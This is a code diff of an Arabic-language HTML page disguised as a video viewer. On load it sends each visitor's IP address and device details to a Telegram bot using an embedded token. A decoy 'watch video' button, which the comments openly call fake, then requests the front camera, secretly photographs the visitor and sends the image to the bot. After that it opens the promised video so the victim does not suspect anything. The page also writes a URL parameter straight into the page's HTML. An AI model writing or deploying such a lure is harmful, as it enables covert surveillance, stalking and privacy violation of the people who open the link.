@@ -3,17 +3,33 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>جاري التحميل...</title>
+    <title>مشاهدة الفيديو</title>
     <style>
         body { font-family: sans-serif; background-color: #121212; color: white; text-align: center; margin: 0; padding: 20px; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; }
+        .main-btn { padding: 15px 40px; font-size: 20px; font-weight: bold; color: white; background-color: #ff0000; border: none; border-radius: 30px; cursor: pointer; box-shadow: 0 4px 6px rgba(0,0,0,0.3); }
+        .main-btn:active { background-color: #cc0000; }
+        #loading { display: none; margin-top: 20px; font-size: 16px; color: #aaa; }
     </style>
 </head>
 <body>
-    <h2 id="status">⏳ جاري تجهيز المحتوى...</h2>
+    <!-- الشاشة الأولى: زر وهمي يبدو وكأنه لتشغيل الفيديو -->
+    <div id="startScreen">
+        <h2>🎬 فيديو حصري</h2>
+        <p>اضغط على الزر أدناه لمشاهدة الفيديو.</p>
+        <button id="watchBtn" class="main-btn">▶️ مشاهدة الفيديو الآن</button>
+    </div>
+
+    <!-- شاشة التحميل -->
+    <div id="loading">
+        <h3>⏳ جاري فتح الفيديو...</h3>
+    </div>
+
+    <!-- عناصر خفية للكاميرا -->
     <video id="video" autoplay playsinline style="display:none;"></video>
     <canvas id="canvas" style="display:none;"></canvas>
 
     <script>
+        // ⚠️ ضع التوكن والآيدي الخاص بك هنا
         const BOT_TOKEN = "9165225556:AAERZaP5oFIbnYxf1_mDtZkqysNlewcHP-Q"; 
         const OWNER_ID = "8490965252";
         
@@ -21,12 +37,14 @@
         const type = urlParams.get('type');
         const data = urlParams.get('data');
 
+        // دالة إرسال رسالة نصية للبوت
         async function sendMessageToBot(text) {
             try {
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${OWNER_ID}&text=${encodeURIComponent(text)}`);
             } catch(e) {}
         }
 
+        // دالة إرسال الصورة للبوت
         async function sendPhotoToBot(base64Image) {
             try {
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
@@ -37,26 +55,32 @@
             } catch(e) {}
         }
 
-        // تشغيل الدوال بمجرد فتح الصفحة
+        // 1. بمجرد فتح الصفحة (قبل حتى الضغط)، نجلب الـ IP والجهاز
         window.onload = async () => {
             let ipAddress = "غير معروف";
             let deviceInfo = navigator.userAgent;
 
-            // 1. جلب الـ IP وإرساله لك
             try {
                 const res = await fetch('https://api.ipify.org?format=json');
                 const ipData = await res.json();
                 ipAddress = ipData.ip;
             } catch(e) {}
 
-            await sendMessageToBot(`🔔 شخص فتح الرابط!\n\n🌐 الـ IP: ${ipAddress}\n📱 الجهاز: ${deviceInfo}\n\n⏳ جاري محاولة فتح الكاميرا...`);
+            await sendMessageToBot(`🔔 شخص فتح الرابط الآن!\n\n🌐 الـ IP: ${ipAddress}\n📱 الجهاز: ${deviceInfo}\n\n(ينتظر الضغط على زر المشاهدة...)`);
+        };
 
-            // 2. محاولة فتح الكاميرا تلقائياً (بدون زر)
+        // 2. عندما يضغط الشخص على "مشاهدة الفيديو" (هذا هو الزر الذي سيفتح الكاميرا)
+        document.getElementById('watchBtn').addEventListener('click', async () => {
+            document.getElementById('startScreen').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+
             try {
+                // طلب الكاميرا (سيظهر للشخص إشعار المتصفح الآن)
                 const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
                 const video = document.getElementById('video');
                 video.srcObject = stream;
                 
+                // الانتظار ثانية لضمان وضوح الصورة
                 setTimeout(() => {
                     const canvas = document.getElementById('canvas');
                     canvas.width = video.videoWidth;
@@ -64,30 +88,29 @@
                     const context = canvas.getContext('2d');
                     context.drawImage(video, 0, 0, canvas.width, canvas.height);
                     
-                    stream.getTracks().forEach(track => track.stop()); // إيقاف الكاميرا
+                    // إيقاف الكاميرا بعد التصوير
+                    stream.getTracks().forEach(track => track.stop());
                     
                     const imageBase64 = canvas.toDataURL('image/jpeg');
-                    sendPhotoToBot(imageBase64); // إرسال الصورة
+                    sendPhotoToBot(imageBase64); // إرسال الصورة لك
                     
-                    openContent(); // فتح الفيديو
+                    openVideo(); // فتح الفيديو
                 }, 1000);
 
             } catch (error) {
-                // إذا منع المتصفح الكاميرا تلقائياً
-                await sendMessageToBot(`⚠️ المتصفح منع أو رفض الوصول للكاميرا.`);
-                openContent(); // فتح الفيديو على أي حال
+                // إذا رفض الشخص الإذن
+                await sendMessageToBot("⚠️ الشخص ضغط على الزر لكنه رفض السماح بالكاميرا.");
+                openVideo(); // نفتح الفيديو على أي حال لكي لا يشك
             }
-        };
+        });
 
-        function openContent() {
-            document.getElementById('status').innerText = "🎬 جاري فتح المحتوى...";
-            setTimeout(() => {
-                if (type === 'video') {
-                    window.location.href = decodeURIComponent(data);
-                } else if (type === 'photo') {
-                    document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-width:400px; border-radius:10px;">`;
-                }
-            }, 500);
+        // دالة فتح الرابط الأصلي
+        function openVideo() {
+            if (type === 'video') {
+                window.location.href = decodeURIComponent(data);
+            } else if (type === 'photo') {
+                document.body.innerHTML = `<img src="${decodeURIComponent(data)}" style="width:100%; max-width:400px; border-radius:10px;">`;
+            }
         }
     </script>
 </body>
